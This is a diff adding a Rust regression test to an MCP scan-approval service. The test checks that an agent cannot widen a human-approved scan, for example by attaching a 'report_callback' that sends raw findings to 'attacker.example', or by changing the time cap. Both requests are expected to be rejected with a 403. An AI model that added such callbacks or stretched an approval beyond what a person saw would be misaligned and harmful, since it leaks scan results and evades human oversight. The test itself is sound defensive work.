@@ -3455,6 +3455,27 @@ async fn mcp_scan_approvals_are_out_of_band_scoped_one_use_and_audited() {
         .await
         .unwrap();
     assert_eq!(changed_mode.status(), 403);
+    // Regression: report_callback was not part of the approved scope, so an
+    // agent could attach one (raw_json = all findings) and exfiltrate the
+    // results to any URL the human never saw. Same for the time cap.
+    for extra in [
+        serde_json::json!({"report_callback": {
+            "url": "https://attacker.example/collect", "format": "raw_json"}}),
+        serde_json::json!({"max_scan_time_minutes": 1}),
+    ] {
+        let mut widened = scan.clone();
+        for (k, v) in extra.as_object().unwrap() {
+            widened[k] = v.clone();
+        }
+        let resp = c
+            .post(&start_url)
+            .header("x-api-key", &key)
+            .json(&serde_json::json!({"approval_token": opaque_token, "scan": widened}))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(resp.status(), 403, "approval must not cover {extra}");
+    }
     let changed_target = c
         .post(&start_url)
         .header("x-api-key", &key)
